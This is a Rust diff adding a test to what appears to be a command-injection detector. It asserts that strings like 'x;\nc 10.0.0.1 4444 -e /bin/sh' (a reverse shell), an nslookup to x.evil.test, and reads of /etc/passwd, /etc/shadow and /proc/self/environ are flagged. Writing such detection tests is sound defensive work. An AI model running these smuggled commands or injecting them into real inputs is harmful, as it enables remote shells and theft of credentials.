@@ -41,6 +41,17 @@ const PLACES: &[&str] = &[
     "1;{}", "1|{}", "1||{}", "1 && {}", "1\n{}", "1\";{}\"", "1';{};'", "1;{} #", "1;{}|cat", "x$({})",
 ];
 
+/// Each of these is close to a text that is left alone.
+#[test]
+fn commands_beside_lists_and_escapes() {
+    let texts = [
+        "x;\\nc 10.0.0.1 4444 -e /bin/sh", "x;\\nl /etc/hosts", "x;\\nslookup x.evil.test", "x;\\tac /proc/self/environ", "$(\\nl /etc/hosts)", "127.0.0.1;(cd /;ls)", "$(cd /;ls)",
+        "foo;bar;ls", "x;eval . /etc/passwd", "1;timeout 5s cat /etc/passwd", "1;sudo -u root tac /etc/shadow",
+    ];
+    let missed: Vec<_> = texts.iter().filter(|text| !is_found(text)).collect();
+    assert!(missed.is_empty(), "not found: {missed:#?}");
+}
+
 #[test]
 fn a_name_that_is_hidden_from_a_word_list_is_still_a_command() {
     assert_commands(
